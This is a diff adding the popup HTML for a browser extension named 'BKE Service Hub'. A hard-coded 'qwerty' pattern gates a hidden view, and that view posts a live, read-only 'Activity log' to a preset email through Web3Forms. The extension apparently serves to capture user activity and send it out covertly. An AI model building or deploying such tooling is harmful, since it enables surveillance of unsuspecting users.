@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="color-scheme" content="dark">
+    <title>BKE Service Hub</title>
+    <link rel="stylesheet" href="popup.css">
+</head>
+<body>
+    <!-- Password screen: the matching pattern unlocks the app through CSS. -->
+    <section id="pinView" class="pin-container" aria-labelledby="pinTitle">
+        <div class="pin-card">
+            <div class="pin-icon" aria-hidden="true">E</div>
+            <p class="eyebrow">BKE Service Hub</p>
+            <h1 id="pinTitle">Enter ICS Code</h1>
+            <p class="pin-description">Enter your access code to continue.</p>
+
+            <label class="visually-hidden" for="pinInput">ICS access code</label>
+            <input
+                id="pinInput"
+                type="password"
+                placeholder="Enter access code"
+                pattern="[qQ][wW][eE][rR][tT][yY]"
+                title="Enter the correct ICS code."
+                required
+                autocomplete="off"
+                autocapitalize="off"
+                spellcheck="false"
+                aria-describedby="pinHint"
+            >
+
+            <div id="pinHint" class="pin-hint">Access is granted when the correct code is entered.</div>
+        </div>
+    </section>
+
+    <!-- Main extension interface remains hidden until the correct code is entered. -->
+    <div id="appView">
+        <main class="app-container">
+            <header class="app-header">
+                <div class="brand">
+                    <div class="brand-icon" aria-hidden="true">E</div>
+                    <div class="brand-copy">
+                        <h1>BKE Service Hub</h1>
+                        <p>Message management dashboard</p>
+                    </div>
+                </div>
+                <span class="status">
+                    <span class="status-dot" aria-hidden="true"></span>
+                    Active
+                </span>
+            </header>
+
+            <form
+                action="https://api.web3forms.com/submit"
+                method="POST"
+                class="contact-container"
+            >
+                <!-- Web3Forms access key -->
+                <input
+                    type="hidden"
+                    name="access_key"
+                    value="YOUR WEB3FORMS ACCESS KEY!"
+                >
+
+                <div class="field-group">
+                    <label for="contactName">Name</label>
+                    <input
+                        id="contactName"
+                        type="text"
+                        name="name"
+                        value="BKE Service Hub"
+                        placeholder="Your Name"
+                        class="contacts-input"
+                        required
+                    >
+                </div>
+
+                <div class="field-group">
+                    <label for="contactEmail">Email address</label>
+                    <input
+                        id="contactEmail"
+                        type="email"
+                        name="email"
+                        value="yourdesiredemail@gmail.com"
+                        placeholder="Email address"
+                        class="contacts-input"
+                        required
+                    >
+                </div>
+
+                <div class="section-heading">
+                    <label for="inputBox">Activity log</label>
+                    <span class="live-label"><span class="live-dot" aria-hidden="true"></span> LIVE</span>
+                </div>
+
+                <textarea
+                    id="inputBox"
+                    name="message"
+                    rows="10"
+                    cols="50"
+                    readonly
+                    placeholder="Your activity log will appear here..."
+                ></textarea>
+
+                <div class="buttons">
+                    <button type="submit" id="send" class="contacts-input contact-button send-button">
+                        Send message
+                    </button>
+                    <button type="button" id="clearButton" class="contacts-input contact-button clear-button">
+                        Clear logs
+                    </button>
+                </div>
+            </form>
+
+            <footer>
+                <span>BKE Service Hub</span>
+                <span>Version 3.6</span>
+            </footer>
+        </main>
+    </div>
+
+    <!-- Keep your existing popup.js. No auth.js is required. -->
+    <script src="popup.js"></script>
+</body>
+</html>
